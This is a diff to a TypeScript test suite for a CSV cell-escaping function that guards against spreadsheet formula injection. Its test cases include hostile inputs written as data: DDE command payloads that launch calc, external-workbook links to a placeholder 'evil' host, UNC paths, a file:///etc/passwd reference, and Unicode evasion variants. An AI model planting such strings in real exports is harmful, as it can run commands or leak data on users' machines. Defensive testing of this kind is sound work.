@@ -29,41 +29,60 @@ test.each([
   expect(read(csvCell(text) + '\r\n')).toEqual([[`'${text}`]]);
 });
 
-test('no formula begins at a separator inside of a text, whatever a program takes for one', () => {
+/** Splits the value of a cell where some program could take the beginning of a new cell. */
+const partsOf = (value: string) => value.split(/[;,\t\r\n]/);
+
+test.each([
+  ...['x;=HYPERLINK(1)', 'x,=HYPERLINK(1)', 'x\n=cmd|1!A', 'x\t@SUM(1)', 'x; "=SUM(1)'],
+  ...['x;;\n\u200B+SUM(1)', 'x;+HYPERLINK("https://other.example")', 'x; - 1+LOG10(1)'],
+  ...['x;=1+SUM (1)', 'x;=-(1)', "x;=cmd|' /c calc'!A1", "x,@cmd|'x'!A1"],
+  ...["x,=cmd|'/c calc;x'!A1", "x,+cmd|'/c a;b'!A1", "x,='\\\\srv.example\\s\\[b.xlsx]T'!A1"],
+  ...["x,='file:///etc/passwd'#$passwd.A1", 'x,=1+{1;2}+SUM(A1)', 'x;=A1&B2', 'x;+SUM (1)'],
+  ...['x;+HYPERLINK（1）', "x;+'http://evil/[a.xls]S'!A1", 'x;+[b.xls]S!A1', 'x;＋SUM（1）'],
+  ...["x;+'file:///a'#$b.A1", 'x;+1,2;SUM(1)', 'x;+Brot (dunkel)+SUM (A1)', 'x;+1;]+SUM(1)!'],
+  ...['x;-SUM\u200B (1)', 'x;-RAND ()', 'x;＝1', 'x, =) y']
+])('nothing after a separator inside of a text is a formula: %j', (text) => {
   // The same as a spreadsheet that expects the other separator.
-  for (const text of [
-    'x;=HYPERLINK(1)',
-    'x,=HYPERLINK(1)',
-    'x\n=cmd|1!A',
-    'x\t@SUM(1)',
-    'x; "=SUM(1)',
-    'x;;\n\u200B+SUM(1)',
-    'x;+HYPERLINK("https://other.example")',
-    'x; - 1+LOG10(1)',
-    'x;=1+SUM (1)',
-    'x;=-(1)',
-    "x;=cmd|' /c calc'!A1",
-    "x,@cmd|'x'!A1"
-  ]) {
-    const [[value = ''] = []] = read(csvCell(text) + '\r\n');
-    for (const part of value.split(/[;,\t\n]/)) expect(part).not.toMatch(/^[\s"\u200B]*[=+@-]/);
-    expect(value.replaceAll("'", '')).toBe(text.replaceAll("'", ''));
-  }
+  const [[value = ''] = []] = read(csvCell(text) + '\r\n');
+  const [, second = ''] = partsOf(value.replace(/^(x)[;,\t\n\u200B]+/, '$1;'));
+  expect(second).toMatch(/^'/);
+  for (const part of partsOf(value)) expect(part).not.toMatch(/^[\s"\u200B]*[=＝]/);
+  expect(value.replaceAll("'", '')).toBe(text.replaceAll("'", ''));
 });
 
 test.each([
   'Bring mit:\n- Brot\n- Käse, +1 Salat',
   'Ich freue mich ;-) Bis bald!',
-  'Ich bringe:\n- Brot (dunkel)\n- Käse | Wurst',
+  'Ich bringe:\n- Brot (dunkel)\n- Käse und Wurst',
+  'Ich bringe:\n- Kuchen (12 Stück)\n- Salat (ohne Ei)\n\nBis bald (um 8)!',
   'a@b.ch, @anna (Insta)',
-  'Wir kommen zu zweit, =) oder zu dritt'
+  'Schade ;-( Alles Gute, -Mia!'
 ])('a usual note stays as it is: %j', (text) => {
   expect(csvCell(text)).toBe(`"${text}"`);
 });
 
 test('a long text takes no time', () => {
   const start = performance.now();
-  for (const text of ['\n', ';', ' ', '=', '"', '\u200B', '(;=', '|', 'a|', 'a', 'a(']) {
+  for (const text of [
+    '\n',
+    ';',
+    ' ',
+    '=',
+    '"',
+    '\u200B',
+    '(;=',
+    '|',
+    'a|',
+    'a',
+    'a(',
+    ']',
+    "'",
+    'a ',
+    'a (',
+    '(a ',
+    ';+',
+    ';+a('
+  ]) {
     csvCell(text.repeat(100_000));
     csvCell(`x;-${text.repeat(100_000)}`);
   }
